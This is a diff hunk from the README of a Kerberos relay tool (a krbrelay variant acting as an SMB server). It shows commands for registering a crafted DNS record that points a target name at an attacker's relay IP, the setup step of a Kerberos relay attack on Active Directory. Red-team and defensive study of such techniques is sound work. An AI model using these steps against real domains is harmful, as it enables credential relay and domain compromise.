@@ -9,7 +9,6 @@ This krbrelay version acts as an SMB server (instead of DCOM) to relay Kerberos 
 
 ```bash
 #Create a DNS entry for the target server_name you want to relay the kerberos AP-REQ as: <server_name>1UWhRCAAAAAAAAAAAAAAAAAAAAAAAAAAAAwbEAYBAAAA and #mapped to your listener/relay IP. Domain users can typically perform secure DNS updates, for example you can use powershell script invoke-dnsupdate
-
 #on Windows attacker box:
 invoke-DNSUpdate -DNSName adcs-mylab1UWhRCAAAAAAAAAAAAAAAAAAAAAAAAAAAAwbEAYBAAAA -DNSData 192.168.1.88
 
